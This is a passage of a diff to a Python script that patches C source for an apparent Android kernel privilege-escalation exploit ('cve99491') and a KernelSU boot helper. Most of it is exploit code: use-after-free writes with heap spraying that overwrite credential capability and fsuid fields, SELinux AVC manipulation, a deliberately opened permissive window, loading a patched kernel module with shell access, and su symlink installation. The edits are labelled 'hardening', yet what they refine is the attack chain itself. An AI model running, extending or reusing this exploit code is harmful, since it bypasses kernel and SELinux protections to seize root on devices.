+                fprintf(stderr, "[-] invalid --cpu spec (e.g. 0-7, 0,2)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--syms")) {
+            if (i + 1 >= argc || !argv[++i][0] ||
+                strlen(argv[i]) >= 480) {
+                fprintf(stderr, "[-] invalid --syms path\n");
+                return 2;
+            }
+            syms = argv[i];
+        } else if (!strcmp(argv[i], "--patch-delay")) {
+            if (i + 1 >= argc ||
+                parse_long_range(argv[++i], 5, 500,
+                                 &patch_delay_ms) != 0) {
+                fprintf(stderr, "[-] invalid --patch-delay (5..500)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--avc-mode")) {
+            if (i + 1 >= argc ||
+                (avc_mode = parse_avc_mode_name(argv[++i])) < 0) {
+                fprintf(stderr, "[-] invalid --avc-mode\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--avc-schedule")) {
+            char *sv, *pp;
+
+            if (i + 1 >= argc) {
+                fprintf(stderr, "[-] missing --avc-schedule value\n");
+                return 2;
+            }
+            sv = argv[++i];
+            pp = sv;
+            if (*pp) {
+                for (;;) {
+                    char *cm, *c1, *c2, *delay_s;
+                    size_t tl;
+                    char tk[64];
+                    int md;
+                    long rp, dm = 0;
+
+                    if (avc_sched_n >= 32) {
+                        fprintf(stderr, "[-] --avc-schedule: too many rounds\n");
+                        return 2;
+                    }
+                    cm = strchr(pp, ',');
+                    tl = cm ? (size_t)(cm - pp) : strlen(pp);
+                    if (tl == 0 || tl >= sizeof(tk)) {
+                        fprintf(stderr, "[-] --avc-schedule: bad entry\n");
+                        return 2;
+                    }
+                    memcpy(tk, pp, tl);
+                    tk[tl] = 0;
+                    c1 = strchr(tk, ':');
+                    if (!c1) {
+                        fprintf(stderr, "[-] --avc-schedule: "
+                                "use mode:rounds[:delay]\n");
+                        return 2;
+                    }
+                    *c1 = 0;
+                    c2 = strchr(c1 + 1, ':');
+                    delay_s = NULL;
+                    if (c2) {
+                        *c2 = 0;
+                        delay_s = c2 + 1;
+                    }
+                    md = parse_avc_mode_name(tk);
+                    if (md < 0 ||
+                        parse_long_range(c1 + 1, 1, 32, &rp) != 0 ||
+                        (delay_s && parse_long_range(delay_s, 1, 500,
+                                                     &dm) != 0) ||
+                        avc_sched_n + (int)rp > 32) {
+                        fprintf(stderr, "[-] --avc-schedule: invalid entry\n");
+                        return 2;
+                    }
+                    for (long rr = 0; rr < rp; rr++) {
+                        avc_sched[avc_sched_n].mode = md;
+                        avc_sched[avc_sched_n].delay_ms = (int)dm;
+                        avc_sched_n++;
+                    }
+                    if (!cm)
+                        break;
+                    pp = cm + 1;
+                    if (!*pp) {
+                        fprintf(stderr, "[-] --avc-schedule: trailing comma\n");
+                        return 2;
+                    }
+                }
+            }
+        } else if (!strcmp(argv[i], "--attempts")) {
+            if (i + 1 >= argc ||
+                parse_long_range(argv[++i], 1, 64, &attempts) != 0) {
+                fprintf(stderr, "[-] invalid --attempts (1..64)\n");
+                return 2;
+            }
+        } else if (!strcmp(argv[i], "--ksud-mode")) {
+            char *m;
+
+            if (i + 1 >= argc) {
+                fprintf(stderr, "[-] missing --ksud-mode value\n");
+                return 2;
+            }
+            m = argv[++i];
+            if (!strcmp(m, "finit_module"))
+                ksud_mode = 0;
+            else if (!strcmp(m, "late-load"))
+                ksud_mode = 1;
+            else {
+                fprintf(stderr, "[-] invalid --ksud-mode\n");
+                return 2;
+            }
+        } else {
+            usage(argv[0]);
+            return 2;
+        }
+    }
+
+'''
+    text = text[:cs] + _cli_new + text[ce:]
+
+    # ---- remaining source-audit hardening in exp.c ----------------------
+    # Default --cpu mask to CPU0 (upstream default) so standalone runs do
+    # not end up with an empty affinity set.
+    _anchor = "    int avc_sched_n = 0;\n    int cpu = 0;\n    const char *syms"
+    if text.count(_anchor) != 1:
+        die("main cpu default anchor not found")
+    text = text.replace(
+        _anchor,
+        "    int avc_sched_n = 0;\n    int cpu = 1;  /* bitmask; default CPU0 */\n"
+        "    const char *syms")
+
+    # sleep_ms_exact: report non-EINTR nanosleep failures.
+    _old = (
+        "    while (nanosleep(&ts, &ts) != 0 && errno == EINTR) {\n"
+        "    }\n"
+    )
+    _new = (
+        "    while (nanosleep(&ts, &ts) != 0) {\n"
+        "        if (errno != EINTR) {\n"
+        "            perror(\"nanosleep\");\n"
+        "            return;\n"
+        "        }\n"
+        "    }\n"
+    )
+    if text.count(_old) != 1:
+        die("sleep_ms_exact loop not found")
+    text = text.replace(_old, _new)
+
+    # trace_read_cpu: retry EINTR, stop on EAGAIN and other errors.
+    _old = (
+        "    while (tot < cap) {\n"
+        "        ssize_t n = read(fd, buf + tot, cap - tot);\n"
+        "        if (n <= 0)\n"
+        "            break;\n"
+        "        tot += (size_t)n;\n"
+        "    }\n"
+    )
+    _new = (
+        "    while (tot < cap) {\n"
+        "        ssize_t n = read(fd, buf + tot, cap - tot);\n"
+        "        if (n < 0 && errno == EINTR)\n"
+        "            continue;\n"
+        "        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK))\n"
+        "            break;\n"
+        "        if (n <= 0)\n"
+        "            break;\n"
+        "        tot += (size_t)n;\n"
+        "    }\n"
+    )
+    if text.count(_old) != 1:
+        die("trace_read_cpu loop not found")
+    text = text.replace(_old, _new)
+
+    # Helper for best-effort cleanup unlinks with diagnostics.
+    _anchor = "/* --- wait-mode child -------------------------------------------------- */\n"
+    if text.count(_anchor) != 1:
+        die("wait-mode child anchor not found")
+    _helper = (
+        "static void unlink_warn(const char *path) {\n"
+        "    if (unlink(path) != 0 && errno != ENOENT)\n"
+        "        fprintf(stderr, \"[-] unlink %s errno=%d\\n\", path, errno);\n"
+        "}\n\n"
+    )
+    text = text.replace(_anchor, _helper + _anchor)
+
+    _old = (
+        "    close(cf);\n"
+        "    unlink(\"/data/local/tmp/ksu.cfg\");\n"
+    )
+    _new = (
+        "    close(cf);\n"
+        "    if (unlink(\"/data/local/tmp/ksu.cfg\") != 0 && errno != ENOENT)\n"
+        "        fprintf(stderr, \"[-] child: unlink ksu.cfg errno=%d\\n\",\n"
+        "                errno);\n"
+    )
+    if text.count(_old) != 1:
+        die("child unlink ksu.cfg not found")
+    text = text.replace(_old, _new)
+
+    _old = (
+        "    unlink(\"/data/local/tmp/go.flag\");\n"
+        "    unlink(\"/data/local/tmp/ksu.cfg\");\n"
+        "    unlink(\"/data/local/tmp/cve99491.out\");\n"
+        "    unlink(\"/data/local/tmp/cve99491.exec.out\");\n"
+        "    unlink(\"/data/local/tmp/cve99491.sh.out\");\n"
+        "    unlink(\"/data/local/tmp/cve99491.ksu.out\");\n"
+    )
+    _new = (
+        "    unlink_warn(\"/data/local/tmp/go.flag\");\n"
+        "    unlink_warn(\"/data/local/tmp/ksu.cfg\");\n"
+        "    unlink_warn(\"/data/local/tmp/cve99491.out\");\n"
+        "    unlink_warn(\"/data/local/tmp/cve99491.exec.out\");\n"
+        "    unlink_warn(\"/data/local/tmp/cve99491.sh.out\");\n"
+        "    unlink_warn(\"/data/local/tmp/cve99491.ksu.out\");\n"
+    )
+    if text.count(_old) != 1:
+        die("main precleanup unlinks not found")
+    text = text.replace(_old, _new)
+
+    _old = "        unlink(\"/data/local/tmp/go.flag\");\n"
+    if text.count(_old) != 1:
+        die("final unlink go.flag not found")
+    text = text.replace(_old,
+                        "        unlink_warn(\"/data/local/tmp/go.flag\");\n")
+
+    # child_final_stage: O_NOFOLLOW|O_CLOEXEC + diagnostics for proof files.
+    _opens = [
+        ("/data/local/tmp/cve99491.ksu.out", "ksu.out", "of", "        "),
+        ("/data/local/tmp/cve99491.exec.out", "exec.out", "of", "            "),
+        ("/data/local/tmp/cve99491.out", "child.out", "pf", "        "),
+        ("/data/local/tmp/cve99491.sh.out", "sh.out", "of", "        "),
+    ]
+    for _path, _tag, _var, _ind in _opens:
+        _cont = _ind + "              "
+        _old = (
+            _ind + "int %s = open(\"%s\",\n" % (_var, _path)
+            + _cont + "O_CREAT | O_WRONLY | O_TRUNC, 0644);\n"
+            + _ind + "if (%s >= 0) {\n" % _var
+        )
+        if text.count(_old) != 1:
+            die("proof file open block not found: " + _tag)
+        _new = (
+            _ind + "int %s = open(\"%s\",\n" % (_var, _path)
+            + _cont + "O_CREAT | O_WRONLY | O_TRUNC |\n"
+            + _cont + "O_NOFOLLOW | O_CLOEXEC, 0644);\n"
+            + _ind + "if (%s < 0)\n" % _var
+            + _ind + "    fprintf(stderr, \"[-] child: open %s errno=%%d\\n\",\n"
+            % _tag
+            + _ind + "            errno);\n"
+            + _ind + "else {\n"
+        )
+        if _tag == "exec.out":
+            _new = (
+                _ind + "int %s = open(\"%s\",\n" % (_var, _path)
+                + _cont + "O_CREAT | O_WRONLY | O_TRUNC |\n"
+                + _cont + "O_NOFOLLOW | O_CLOEXEC, 0644);\n"
+                + _ind + "if (%s < 0) {\n" % _var
+                + _ind + "    fprintf(stderr, \"[-] child exec: open "
+                + _tag + " \"\n"
+                + _ind + "            \"errno=%d\\n\", errno);\n"
+                + _ind + "    _exit(112);\n"
+                + _ind + "}\n"
+                + _ind + "{\n"
+            )
+        text = text.replace(_old, _new)
+
+    # direct_uaf_write failures must stop the capability sequence instead
+    # of being silently ignored.
+    _cap_pairs = [
+        (
+            "        if (need_prm) {\n"
+            "            (void)direct_uaf_write(R + 0x2e, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "            (void)direct_uaf_write(R + 0x32, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "        }\n",
+            "        if (need_prm) {\n"
+            "            if (direct_uaf_write(R + 0x2e, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "            if (direct_uaf_write(R + 0x32, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "        }\n",
+        ),
+        (
+            "        if ((caps[0] & 0x000000000000000eULL) != 0x000000000000000eULL ||\n"
+            "            need_prm) {\n"
+            "            (void)direct_uaf_write(R + 0x36, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "        }\n",
+            "        if ((caps[0] & 0x000000000000000eULL) != 0x000000000000000eULL ||\n"
+            "            need_prm) {\n"
+            "            if (direct_uaf_write(R + 0x36, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "        }\n",
+        ),
+        (
+            "        if ((caps[0] & 0x0000000e00050000ULL) != 0x0000000e00050000ULL) {\n"
+            "            (void)direct_uaf_write(R + 0x3a, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "            fired_w2 = 1;\n"
+            "        }\n",
+            "        if ((caps[0] & 0x0000000e00050000ULL) != 0x0000000e00050000ULL) {\n"
+            "            if (direct_uaf_write(R + 0x3a, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "            fired_w2 = 1;\n"
+            "        }\n",
+        ),
+        (
+            "        if ((caps[0] & 0x0005000000000000ULL) != 0x0005000000000000ULL ||\n"
+            "            (caps[1] & 0xffffULL) != 0x0eULL || fired_w2) {\n"
+            "            (void)direct_uaf_write(R + 0x3e, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "        }\n",
+            "        if ((caps[0] & 0x0005000000000000ULL) != 0x0005000000000000ULL ||\n"
+            "            (caps[1] & 0xffffULL) != 0x0eULL || fired_w2) {\n"
+            "            if (direct_uaf_write(R + 0x3e, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "        }\n",
+        ),
+        (
+            "        if (caps[3] != 0) {\n"
+            "            (void)direct_uaf_write_syn(R + 0x4, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "        }\n",
+            "        if (caps[3] != 0) {\n"
+            "            if (direct_uaf_write_syn(R + 0x4, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "        }\n",
+        ),
+        (
+            "        if (caps[5] != 0) {\n"
+            "            (void)direct_uaf_write_syn(R + 0x18, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "        }\n",
+            "        if (caps[5] != 0) {\n"
+            "            if (direct_uaf_write_syn(R + 0x18, spray_n, spread_ms) < 0) {\n"
+            "                fprintf(stderr, \"[-] caps: UAF write failed\\n\");\n"
+            "                break;\n"
+            "            }\n"
+            "            spray_drain();\n"
+            "        }\n",
+        ),
+    ]
+    for _old, _new in _cap_pairs:
+        if text.count(_old) != 1:
+            die("caps UAF write block not found")
+        text = text.replace(_old, _new)
+
+    _old = (
+        "    (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);\n"
+        "    spray_drain();\n"
+        "    int avc_max_rounds = (int)attempts;\n"
+        "    if (avc_max_rounds < 1) avc_max_rounds = 4;\n"
+        "    else if (avc_max_rounds > 16) avc_max_rounds = 16;\n"
+    )
+    _new = (
+        "    if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0) {\n"
+        "        fprintf(stderr, \"[-] avc: fsuid zero write failed\\n\");\n"
+        "        if (go >= 0) {\n"
+        "            char q = 'Q';\n"
+        "            (void)!write(go, &q, 1);\n"
+        "        }\n"
+        "        _exit(1);\n"
+        "    }\n"
+        "    spray_drain();\n"
+        "    if (attempts < 1)\n"
+        "        attempts = 4;\n"
+        "    else if (attempts > 16)\n"
+        "        attempts = 16;\n"
+        "    int avc_max_rounds = (int)attempts;\n"
+    )
+    if text.count(_old) != 1:
+        die("avc fsuid/attempts block not found")
+    text = text.replace(_old, _new)
+
+    # AVC mode writes: check return values instead of discarding them.
+    _avc_checks = [
+        (
+            "        if (!rb.open_ok) {\n"
+            "            (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);\n"
+            "            spray_drain();\n"
+            "            continue;\n"
+            "        }\n",
+            "        if (!rb.open_ok) {\n"
+            "            if (direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms) < 0)\n"
+            "                fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "            spray_drain();\n"
+            "            continue;\n"
+            "        }\n",
+        ),
+        (
+            "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                       spread_ms);\n"
+            "                spray_drain();\n"
+            "                sleep_ms_exact(cur_delay);\n",
+            "                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                     spread_ms) < 0) {\n"
+            "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                    break;\n"
+            "                }\n"
+            "                spray_drain();\n"
+            "                sleep_ms_exact(cur_delay);\n",
+        ),
+        (
+            "                for (int ci = 0; ci < rep_n; ci++) {\n"
+            "                    (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                           spread_ms);\n"
+            "                    spray_drain();\n"
+            "                }\n",
+            "                int wfail = 0;\n"
+            "                for (int ci = 0; ci < rep_n; ci++) {\n"
+            "                    if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                         spread_ms) < 0) {\n"
+            "                        fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                        wfail = 1;\n"
+            "                        break;\n"
+            "                    }\n"
+            "                    spray_drain();\n"
+            "                }\n"
+            "                if (wfail)\n"
+            "                    break;\n",
+        ),
+        (
+            "                        (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                               spread_ms);\n"
+            "                        spray_drain();\n"
+            "                        sleep_ms_exact(cur_delay);\n",
+            "                        if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
+            "                                             spread_ms) < 0) {\n"
+            "                            fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                            break;\n"
+            "                        }\n"
+            "                        spray_drain();\n"
+            "                        sleep_ms_exact(cur_delay);\n",
+        ),
+        (
+            "                (void)direct_uaf_write(rb.cand[0] + 28, spray_n,\n"
+            "                                       spread_ms);\n"
+            "                spray_drain();\n"
+            "                sleep_ms_exact(cur_delay);\n",
+            "                if (direct_uaf_write(rb.cand[0] + 28, spray_n,\n"
+            "                                     spread_ms) < 0) {\n"
+            "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
+            "                    break;\n"
+            "                }\n"
+            "                spray_drain();\n"
+            "                sleep_ms_exact(cur_delay);\n",
+        ),
+    ]
+    for _old, _new in _avc_checks:
+        if text.count(_old) != 1:
+            die("avc UAF write block not found")
+        text = text.replace(_old, _new)
+
+    # M3: reflect a child that exits non-zero during the final-stage wait.
+    _old = (
+        "            if (r == child) {\n"
+        "                printf(\"[+] child shell exited status=%#x\\n\", status);\n"
+        "                break;\n"
+        "            }\n"
+    )
+    _new = (
+        "            if (r == child) {\n"
+        "                printf(\"[+] child shell exited status=%#x\\n\", status);\n"
+        "                if (!(WIFEXITED(status) && WEXITSTATUS(status) == 0))\n"
+        "                    final_stage_ok = 0;\n"
+        "                break;\n"
+        "            }\n"
+    )
+    if text.count(_old) != 1:
+        die("child waitpid block not found")
+    text = text.replace(_old, _new)
+
+    # L4: debug log used the old cred size literal.
+    _old = 'fprintf(stderr, "[t] req=0xb0 site=%#llx ptr=%#llx\\n",'
+    _new = 'fprintf(stderr, "[t] req=0xa8 site=%#llx ptr=%#llx\\n",'
+    if text.count(_old) == 1:
+        text = text.replace(_old, _new)
+
     open(path, "w").write(text)
 
     # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
@@ -1842,22 +2988,76 @@ static int direct_uaf_write_ex("""
     };
     DIR *app = opendir("/data/app");
     struct dirent *e;"""
-    fma_new = """static int read_manager_pkg(char *out, size_t cap)
+    fma_new = """static int valid_pkg_name(const char *s)
 {
-    FILE *f = fopen("/data/local/tmp/ksu-pkg.txt", "r");
-    if (!f) return -1;
-    if (!fgets(out, (int)cap, f)) { fclose(f); return -1; }
-    fclose(f);
-    size_t n = strlen(out);
-    while (n > 0 && (out[n-1] == '\\n' || out[n-1] == '\\r' || out[n-1] == ' '))
-        out[--n] = 0;
-    return n > 0 ? 0 : -1;
+    size_t n = strlen(s), label = 0;
+    int dot = 0;
+
+    if (n == 0 || n >= 128)
+        return 0;
+    for (size_t i = 0; i < n; i++) {
+        unsigned char c = (unsigned char)s[i];
+
+        if (c == '.') {
+            if (label == 0)
+                return 0;
+            label = 0;
+            dot = 1;
+            continue;
+        }
+        if (label == 0) {
+            if (!((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z')))
+                return 0;
+        } else if (!((c >= 'a' && c <= 'z') ||
+                     (c >= 'A' && c <= 'Z') ||
+                     (c >= '0' && c <= '9') || c == '_')) {
+            return 0;
+        }
+        label++;
+    }
+    return dot && label > 0;
+}
+
+static int read_manager_pkg(char *out, size_t cap)
+{
+    int f;
+    struct stat st;
+    ssize_t n;
+    size_t len;
+
+    if (cap < 2)
+        return -1;
+    f = open("/data/local/tmp/ksu-pkg.txt",
+             O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
+    if (f < 0)
+        return -1;
+    if (fstat(f, &st) != 0 || !S_ISREG(st.st_mode) ||
+        st.st_size < 0 || st.st_size >= (off_t)cap) {
+        close(f);
+        return -1;
+    }
+    n = read(f, out, cap - 1);
+    close(f);
+    if (n <= 0)
+        return -1;
+    out[n] = 0;
+    len = (size_t)n;
+    while (len > 0 && (out[len - 1] == '\\n' ||
+                       out[len - 1] == '\\r' ||
+                       out[len - 1] == ' ' || out[len - 1] == '\\t'))
+        out[--len] = 0;
+    if (!valid_pkg_name(out)) {
+        printf("[-] ksu: ignoring invalid ksu-pkg.txt value\\n");
+        out[0] = 0;
+        return -1;
+    }
+    return 0;
 }
 
 static int find_manager_apk(char *out, size_t cap)
 {
     char dyn[128] = "";
-    const char *pkgs[6];
+    const char *pkgs[8];
     size_t npkgs = 0;
     DIR *app;
     struct dirent *e;
@@ -1868,7 +3068,9 @@ static int find_manager_apk(char *out, size_t cap)
     pkgs[npkgs++] = "me.weishu.kernelsu";
     pkgs[npkgs++] = "com.derq31.kernelsu";
     pkgs[npkgs++] = "com.king.kernelsu";
-    pkgs[npkgs] = NULL;
+    pkgs[npkgs++] = "com.resukisu.resukisu";
+    pkgs[npkgs++] = "me.yuki.fina";
+    pkgs[npkgs++] = "com.sukisu.nova";
     app = opendir("/data/app");"""
     if k.count(fma_old) != 1:
         die("ksu_boot find_manager_apk block not found")
@@ -1879,30 +3081,820 @@ static int find_manager_apk(char *out, size_t cap)
                 char apk[600];
 
                 if (strncmp(c->d_name, pkgs[i], n) != 0 ||"""
-    fml_new = """            for (size_t i = 0; i < sizeof(pkgs) / sizeof(pkgs[0]); i++) {
+    fml_new = """            for (size_t i = 0; i < npkgs; i++) {
                 size_t n;
                 char apk[600];
 
-                if (!pkgs[i])
-                    continue;
                 n = strlen(pkgs[i]);
                 if (strncmp(c->d_name, pkgs[i], n) != 0 ||"""
     if k.count(fml_old) != 1:
         die("ksu_boot pkgs loop not found")
     k = k.replace(fml_old, fml_new)
 
+    # ---- source-audit hardening in ksu_boot.c ---------------------------
+    # Prefer the pushed libksud.so over a stale /data/adb/ksud, update the
+    # comment, and try both installed lib directories.
+    _s = k.index("/* Make /data/adb/ksud available")
+    _e = k.index("/* Extract the android13-5.15 module", _s)
+    _new = r'''/* Make /data/adb/ksud available and executable (ksu_file label). */
+static int ensure_ksud(void)
+{
+    char apk[512] = "", lib[600];
+    char *slash;
+
+    /* diting: the app pushes the libksud.so matching the active manager.
+     * Refresh /data/adb/ksud from it first so switching managers cannot
+     * load the new kernelsu.ko with a stale userspace. */
+    if (file_size(KSU_KSDSRC) > 0) {
+        if (copy_file(KSU_KSDSRC, KSU_KSud, 0755) != 0) {
+            printf("[-] ksu: cannot copy %s\n", KSU_KSDSRC);
+            return -1;
+        }
+        return set_ksu_label(KSU_KSud);
+    }
+    if (file_size(KSU_KSud) > 0) {
+        if (set_ksu_label(KSU_KSud) != 0)
+            return -1;
+        return 0;
+    }
+    if (find_manager_apk(apk, sizeof apk) != 0) {
+        printf("[-] ksu: no manager apk and no %s\n", KSU_KSud);
+        return -1;
+    }
+    snprintf(lib, sizeof lib, "%s", apk);
+    slash = strrchr(lib, '/');
+    if (!slash)
+        return -1;
+    *slash = 0;
+    {
+        static const char *const rels[] = {
+            "/lib/arm64/libksud.so",
+            "/lib/arm64-v8a/libksud.so",
+        };
+        size_t blen = strlen(lib);
+        int found = 0;
+
+        for (size_t i = 0; i < sizeof(rels) / sizeof(rels[0]); i++) {
+            size_t rlen = strlen(rels[i]);
+
+            if (blen + rlen >= sizeof lib)
+                continue;
+            memcpy(lib + blen, rels[i], rlen + 1);
+            if (access(lib, R_OK) == 0) {
+                found = 1;
+                break;
+            }
+        }
+        if (!found) {
+            printf("[-] ksu: libksud.so missing under %s\n", lib);
+            return -1;
+        }
+    }
+    if (copy_file(lib, KSU_KSud, 0755) != 0) {
+        printf("[-] ksu: cannot copy %s\n", lib);
+        return -1;
+    }
+    return set_ksu_label(KSU_KSud);
+}
+
+'''
+    k = k[:_s] + _new + k[_e:]
+
+    # Enforcing restore helper + checked ksu_load_module.
+    _anchor = "/* finit_module the module the parent patched for this boot. */\n"
+    if k.count(_anchor) != 1:
+        die("ksu_boot load module anchor not found")
+    _helper = r'''static int restore_enforcing(const char *where)
+{
+    if (write_text_file("/sys/fs/selinux/enforce", "1") != 0) {
+        printf("[-] ksu: restore enforce write failed (%s) errno=%d\n",
+               where, errno);
+        return -1;
+    }
+    if (read_int_file("/sys/fs/selinux/enforce") != 1) {
+        printf("[-] ksu: enforce is not 1 after restore (%s)\n", where);
+        return -1;
+    }
+    return 0;
+}
+
+'''
+    k = k.replace(_anchor, _helper + _anchor)
+
+    _s = k.index("static int ksu_load_module(void)\n{")
+    _e = k.index("static int ksu_grant_root(void)", _s)
+    _new = r'''static int ksu_load_module(void)
+{
+    int fd;
+
+    if (file_size(KSU_KO_PATCHED) <= 0) {
+        printf("[-] ksu: %s missing\n", KSU_KO_PATCHED);
+        return -1;
+    }
+    /* The parent patched the module while its fsuid still owned
+     * /data/local/tmp; this process runs with fsuid 0 and cannot create
+     * the temporary file there.  The permissive window is already open,
+     * so the ksu_file label is not needed. */
+    printf("[ksu] permissive: skipping ksu_file label\n");
+    ksu_sync();
+    fd = open(KSU_KO_PATCHED, O_RDONLY | O_CLOEXEC);
+    if (fd < 0)
+        return -1;
+    errno = 0;
+    {
+        long rc = syscall(SYS_finit_module, fd, "allow_shell=1", 0);
+        int fe = errno;
+        int enf_err;
+
+        close(fd);
+        /* Close the window immediately, before any logging or
+         * userspace work. */
+        enf_err = restore_enforcing("finit_module");
+        printf("[ksu] finit_module=%ld errno=%d enforce=%d\n", rc, fe,
+               read_int_file("/sys/fs/selinux/enforce"));
+        ksu_sync();
+        if (rc != 0 || enf_err != 0)
+            return -1;
+    }
+    return 0;
+}
+
+'''
+    k = k[:_s] + _new + k[_e:]
+
+    # Checked userspace install: GRANT_ROOT failures count, mkdir/chmod/
+    # unlink/symlink results are checked, and late-load KMI comes from uname.
+    _s = k.index("/* Install the ksud userspace and enable shell su compatibility. */")
+    _e = k.index("int ksu_boot_inline(unsigned long long slide", _s)
+    _new = r'''/* Install the ksud userspace and enable shell su compatibility. */
+static int ksu_install_userspace(void)
+{
+    char out[1024];
+    char kmi[32] = "android12-5.10";
+    char rel[128] = "";
+    int fails = 0;
+
+    if (mkdir("/data/adb/ksu", 0700) != 0 && errno != EEXIST) {
+        printf("[!] ksu: mkdir /data/adb/ksu failed: %s\n",
+               strerror(errno));
+        fails++;
+    }
+    if (mkdir("/data/adb/ksu/bin", 0700) != 0 && errno != EEXIST) {
+        printf("[!] ksu: mkdir /data/adb/ksu/bin failed: %s\n",
+               strerror(errno));
+        fails++;
+    }
+    if (mkdir("/data/adb/modules", 0700) != 0 && errno != EEXIST) {
+        printf("[!] ksu: mkdir /data/adb/modules failed: %s\n",
+               strerror(errno));
+        fails++;
+    }
+    if (ensure_ksud() != 0)
+        return -1;
+    if (chmod(KSU_KSud, 0755) != 0) {
+        printf("[!] ksu: chmod %s failed: %s\n", KSU_KSud,
+               strerror(errno));
+        fails++;
+    }
+    if (unlink("/data/adb/ksu/bin/su") != 0 && errno != ENOENT) {
+        printf("[!] ksu: unlink su failed: %s\n", strerror(errno));
+        fails++;
+    }
+    if (unlink("/data/adb/ksu/bin/ksud") != 0 && errno != ENOENT) {
+        printf("[!] ksu: unlink ksud link failed: %s\n", strerror(errno));
+        fails++;
+    }
+    if (symlink(KSU_KSud, "/data/adb/ksu/bin/su") != 0) {
+        printf("[!] ksu: symlink su failed: %s\n", strerror(errno));
+        fails++;
+    }
+    if (symlink(KSU_KSud, "/data/adb/ksu/bin/ksud") != 0) {
+        printf("[!] ksu: symlink ksud failed: %s\n", strerror(errno));
+        fails++;
+    }
+    if (ksu_grant_root() != 0) {
+        printf("[!] ksu: GRANT_ROOT failed\n");
+        fails++;
+    }
+
+    kernel_release(rel, sizeof rel);
+    {
+        const char *ap = strstr(rel, "-android");
+        const char *dot = strchr(rel, '.');
+
+        if (ap && dot) {
+            snprintf(kmi, sizeof kmi, "android%d-%d.%d", atoi(ap + 8),
+                     atoi(rel), atoi(dot + 1));
+        } else {
+            printf("[!] ksu: cannot derive KMI from %s, using %s\n",
+                   rel, kmi);
+        }
+    }
+
+    {
+        const char *ksud_mode = getenv("KSUD_MODE");
+        int use_late = (ksud_mode && !strcmp(ksud_mode, "late-load"));
+
+        if (use_late) {
+            char *late[] = {
+                (char *)KSU_KSud, (char *)"late-load", (char *)"--kmi",
+                kmi, (char *)"--allow-shell", NULL
+            };
+            printf("[ksu] stage: %s late-load --kmi %s\n", KSU_KSud, kmi);
+            if (run_capture(late, out, sizeof out, 60000) != 0) {
+                printf("[!] ksu: late-load rc!=0: %s\n", out);
+                fails++;
+            }
+        } else {
+            char *inst[] = {
+                (char *)KSU_KSud, (char *)"install", NULL
+            };
+            printf("[ksu] stage: %s install\n", KSU_KSud);
+            if (run_capture(inst, out, sizeof out, 60000) != 0) {
+                printf("[!] ksu: install rc!=0: %s\n", out);
+                fails++;
+            }
+        }
+    }
+    return fails;
+}
+
+'''
+    k = k[:_s] + _new + k[_e:]
+
+    _s = k.index("int ksu_boot_inline(unsigned long long slide")
+    _new = r'''int ksu_boot_inline(unsigned long long slide, const char *syms_path)
+{
+    int fails;
+
+    setvbuf(stdout, NULL, _IONBF, 0);
+    if (!syms_path || !*syms_path)
+        syms_path = KSU_SYMS_DEFAULT;
+    printf("[ksu] inline uid=%u euid=%u slide=%#llx syms=%s enforce=%d\n",
+           (unsigned)getuid(), (unsigned)geteuid(), slide, syms_path,
+           read_int_file("/sys/fs/selinux/enforce"));
+    ksu_sync();
+    if (!module_live()) {
+        if (ksu_load_module() != 0 || !module_live()) {
+            printf("[-] ksu: module load failed\n");
+            (void)restore_enforcing("load-failed");
+            printf("[ksu] enforcing restored: %d\n",
+                   read_int_file("/sys/fs/selinux/enforce"));
+            return -1;
+        }
+        if (restore_enforcing("after finit_module") != 0)
+            return -1;
+        /* The permissive window only has to cover finit_module; the
+         * remaining steps are kernel ioctls plus the ksu domain. */
+        printf("[ksu] enforcing restored after finit_module: %d\n",
+               read_int_file("/sys/fs/selinux/enforce"));
+    } else {
+        printf("[ksu] kernelsu already live, skipping finit_module\n");
